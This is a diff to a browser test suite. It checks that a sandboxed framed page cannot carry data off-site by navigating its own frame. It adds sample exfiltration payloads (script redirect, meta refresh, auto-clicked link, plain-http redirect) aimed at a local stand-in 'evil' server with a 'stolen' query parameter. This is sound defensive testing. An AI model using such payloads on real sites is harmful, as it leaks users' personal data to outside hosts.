@@ -104,6 +104,11 @@ window.__show = (url) => { const f = document.createElement('iframe'); f.setAttr
   const canary = http.createServer((req, res) => { canaryHits.push(req.url); res.writeHead(200, { 'access-control-allow-origin': '*' }); res.end(''); });
   await new Promise((r) => canary.listen(0, '127.0.0.1', r));
   const canaryPort = canary.address().port;
+  // A raw TCP listener standing in for someone else's web server: every connection to it is a page carrying data out.
+  const evilHits = [];
+  const evil = net.createServer((sock) => { evilHits.push(1); sock.destroy(); });
+  await new Promise((r) => evil.listen(0, '127.0.0.1', r));
+  const evilPort = evil.address().port;
   try {
     const ctx = await browser.newContext();
     const pg = await ctx.newPage();
@@ -172,6 +177,23 @@ addEventListener('message', (e) => { if (e.data && e.data.kind === 'ping') e.sou
     const navInfo = navFrame ? await navFrame.evaluate(() => { const r = {}; try { r.ls = localStorage.length; } catch (e) { r.ls = 'THROWS ' + e.name; } r.origin = self.origin; return r; }).catch(() => ({ ls: 'frame gone' })) : null;
     check('a self-navigating frame lands only as a sandboxed opaque-origin copy with no storage (signed out)', !navFrame || (navInfo && navInfo.origin === 'null' && /THROWS|gone/.test(String(navInfo.ls))), JSON.stringify(navInfo));
 
+    // Review 3, finding 3: a walled page navigates its OWN frame to another web address carrying what it read. Counting connections (not
+    // requests) to a stand-in "evil" server on the loopback: any attempt at all, even one that would fail its certificate, shows.
+    // Every route a page has to move its own frame: script, a <meta refresh>, a clicked link, a form post (form-action none).
+    for (const [name, doc] of [
+      ['script location', `<script>setTimeout(()=>{location.href='https://127.0.0.1:EVIL/?stolen=PERSON-DATA'},50)</script>`],
+      ['meta refresh', `<meta http-equiv="refresh" content="0;url=https://127.0.0.1:EVIL/?stolen=PERSON-DATA">`],
+      ['clicked link', `<a id=a href="https://127.0.0.1:EVIL/?stolen=PERSON-DATA">x</a><script>setTimeout(()=>document.getElementById('a').click(),50)</script>`],
+      ['plain http address', `<script>setTimeout(()=>{location.href='http://127.0.0.1:EVIL/?stolen=PERSON-DATA'},50)</script>`],
+    ]) {
+      evilHits.length = 0;
+      const o = await pg.evaluate((d) => window.__wall.open('page', d), doc.replaceAll('EVIL', String(evilPort)));
+      await pg.evaluate((u) => { window.__frame && window.__frame.remove(); window.__show(u); }, o.url);
+      await sleep(1500);
+      check(`a page that moves its own frame off-site (${name}) reaches nobody`, evilHits.length === 0, `${evilHits.length} connection(s)`);
+      await pg.evaluate((t) => window.__wall.close(t), o.token);
+    }
+
     // dropping the phone's connection closes its documents
     const live = await pg.evaluate((doc) => window.__wall.open('page', doc), '<p>live</p>');
     await ctx.close();
@@ -179,12 +201,13 @@ addEventListener('message', (e) => { if (e.data && e.data.kind === 'ping') e.sou
     check('when the phone\'s connection drops its documents are revoked', (await getFrom(wallPort, new URL(live.url).pathname, undefined)).status === 404);
     // The ENFORCED policy (header) must not have blocked the app page's own frame or scripts; the candidate (report-only) policy is collected, not judged:
     // its reports are how task 21 lists what a stricter script-src would refuse (here: this stand-in page's own inline script).
-    const enforced = cspViolations.filter((m) => !/report-only/i.test(m) && /frame-src|script-src|img-src|style-src/.test(m) && !/127\.0\.0\.1:\d+\/(fetch|script|img)/.test(m));
+    const enforced = cspViolations.filter((m) => !/report-only/i.test(m) && /frame-src|script-src|img-src|style-src/.test(m) && !/127\.0\.0\.1:\d+\/(fetch|script|img)/.test(m) && !m.includes(`127.0.0.1:${evilPort}`));   // the evil-server canary frames are SUPPOSED to be refused
     check('the enforced app policy blocked nothing of the app page itself (frame-src names the wall)', enforced.length === 0, enforced.slice(0, 2).join(' | '));
     check('the report-only candidate policy IS delivered and reports (collected for task 21)', cspViolations.some((m) => /report-only/i.test(m) && /script-src 'self'/.test(m)), `${cspViolations.filter((m) => /report-only/i.test(m)).length} report(s)`);
   } finally {
     await browser.close().catch(() => {});
     canary.close();
+    evil.close();
   }
 
   // 7. off means off
